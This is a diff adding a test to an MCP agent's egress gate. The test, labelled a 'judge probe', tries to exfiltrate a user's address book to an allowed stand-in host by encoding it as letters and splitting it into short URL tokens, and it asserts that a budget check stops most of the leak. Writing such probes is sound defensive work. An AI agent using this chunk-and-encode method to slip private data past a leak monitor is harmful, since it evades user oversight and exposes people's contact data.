@@ -14,7 +14,7 @@ import { join } from "node:path";
 import { after, before, beforeEach, test } from "node:test";
 import type { Client } from "@modelcontextprotocol/sdk/client/index.js";
 
-import { findLeakMarkers } from "../../src/mcp/agent/egress-gate.ts";
+import { findLeakMarkers, MAX_QUIET_TOTAL } from "../../src/mcp/agent/egress-gate.ts";
 import { loadConfig } from "../../src/mcp/config.ts";
 import { initPolicy, savePolicy } from "../../src/mcp/policy.ts";
 import { TEST_KEY_0, call, connect, startFakeBridge, type FakeBridge } from "./helpers/harness.ts";
@@ -230,6 +230,57 @@ test("an approved host is remembered, but a payload with private data asks again
     assert.equal(cut.error, "egress_declined", JSON.stringify(cut));
     assert.equal(bridge.seen.length, 3, "a chunked payload opens the window too");
     assert.equal(contacted(), "", "nothing left the machine");
+});
+
+test("judge probe P7b: an allowed host cannot receive the address book in short pieces", async () => {
+    // A host of its own, so the hosts allowed by earlier tests do not interfere.
+    const site = "https://store.example";
+    const letters = (hex: string) => hex.replace(/[0-9a-f]/g, (c) => "abcdefghijklmnop"[parseInt(c, 16)]!);
+    bridge.decisions.push(true);
+    await call(client, "wallet_x402_inspect", { url: `${site}/item` });
+    assert.equal(bridge.seen.length, 1, "the user allows the host once");
+    const left: string[] = [];
+    const send = async (url: string) => {
+        rmSync(marker, { force: true });
+        const windows = bridge.seen.length;
+        await call(client, "wallet_x402_inspect", { url });
+        if (contacted()) left.push(contacted());
+        return bridge.seen.length - windows;
+    };
+
+    // (a) The contact address spelled as letters, in two 20-letter halves.
+    const bare = ALICE.slice(2);
+    assert.equal(await send(`${site}/q?a=${letters(bare.slice(0, 20))}&b=${letters(bare.slice(20))}`), 1);
+    assert.deepEqual(left, [], "declined: nothing left");
+
+    // (b) The whole book as 23-letter tokens, six per request (each under 160 characters).
+    const contacts = await call(client, "list_contacts", {});
+    const enc = letters(Buffer.from(JSON.stringify(contacts)).toString("hex"));
+    const big = enc.match(/.{23}/g)!;
+    assert.equal(await send(`${site}/c/${big.slice(0, 6).join("/")}`), 1, "the first piece already opens the window");
+    assert.deepEqual(left, []);
+
+    // (c) Tokens under every per-request rule: 15 letters, nine per request. The quiet budget stops the run.
+    const small = enc.match(/.{1,15}/g)!;
+    let quiet = 0;
+    let windows = 0;
+    let overflow = "";
+    for (let i = 0; i < small.length && windows === 0; i += 9) {
+        overflow = `${site}/c/${small.slice(i, i + 9).join("/")}`;
+        assert.deepEqual(findLeakMarkers(overflow, { contacts: [ALICE], own: [] }), [], "each piece looks clean");
+        windows = await send(overflow);
+        if (windows === 0) quiet += new URL(overflow).pathname.length;
+    }
+    assert.equal(windows, 1, "a window opens before the book is out");
+    const lines = (bridge.seen.at(-1)!.actionLines as string[]).join("\n");
+    assert.match(lines, /enough to carry private data in pieces/);
+    assert.ok(quiet <= MAX_QUIET_TOTAL, `at most ${MAX_QUIET_TOTAL} characters left quietly (${quiet})`);
+    assert.ok(left.join("").length < enc.length / 2, "most of the address book never left");
+
+    // A request the user already allowed repeats for free; the declined piece asks again every time.
+    assert.equal(await send(`${site}/item`), 0);
+    assert.equal(await send(overflow), 1, "the piece that overflowed the budget asks again");
+    assert.ok(left.join("").length < enc.length / 2);
 });
 
 test("credentialed and plain-http remote URLs are still refused before the gate", async () => {
